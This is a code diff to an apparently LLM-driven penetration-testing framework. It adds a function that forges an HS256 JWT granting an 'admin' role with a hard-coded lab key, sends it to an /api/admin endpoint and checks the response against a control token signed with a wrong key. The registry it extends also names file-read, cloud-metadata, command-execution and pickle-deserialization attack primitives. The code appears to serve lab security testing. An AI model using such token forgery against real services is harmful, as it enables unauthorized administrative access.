@@ -132,12 +132,49 @@ def _deser_python(facts: list[Fact], base_url: str) -> Realization:
     )
 
 
+def _forge_session(facts: list[Fact], base_url: str) -> Realization:
+    """伪造 JWT（HS256 弱密钥）→ 访问管理端；对照用错密钥签的同形 token。
+
+    在本地把 token 算出来（不需要网络），再让 http_request 带上它——
+    比让 LLM 现写脚本可复现得多。
+    """
+    import base64
+    import hashlib
+    import hmac
+    import json
+    import time
+
+    def _b64(raw: bytes) -> str:
+        return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
+
+    claims = {"sub": "attacker", "role": "admin", "uid": 999,
+              "exp": int(time.time()) + 3600}
+    header = _b64(json.dumps({"alg": "HS256", "typ": "JWT"},
+                             separators=(",", ":")).encode())
+    payload = _b64(json.dumps(claims, separators=(",", ":")).encode())
+    body = f"{header}.{payload}"
+    good = hmac.new(b"lab-secret-2026", body.encode(), hashlib.sha256).digest()
+    bad = hmac.new(b"definitely-wrong-secret", body.encode(), hashlib.sha256).digest()
+    url = f"{_base_of(facts, base_url)}/api/admin"
+    return Realization(
+        primitive="auth.session_forge",
+        tool="http_request",
+        args={"method": "GET", "url": url,
+              "headers": {"Authorization": f"Bearer {body}.{_b64(good)}"}},
+        control_args={"method": "GET", "url": url,
+                      "headers": {"Authorization": f"Bearer {body}.{_b64(bad)}"}},
+        signal={"kind": "body_regex", "pattern": r"admin_via_forged_jwt|FAKE-ADMIN"},
+        bind={"scheme": "HS256", "role": "admin"},
+    )
+
+
 #: 原语 → 实现器。没有条目的原语走"提示 LLM"降级路径。
 REALIZERS: dict[str, Callable[[list[Fact], str], Realization]] = {
     "http.read_file": _read_file,
     "cloud.metadata": _cloud_metadata,
     "cmd.exec": _cmd_exec,
     "python.pickle": _deser_python,
+    "auth.session_forge": _forge_session,
 }
 
 
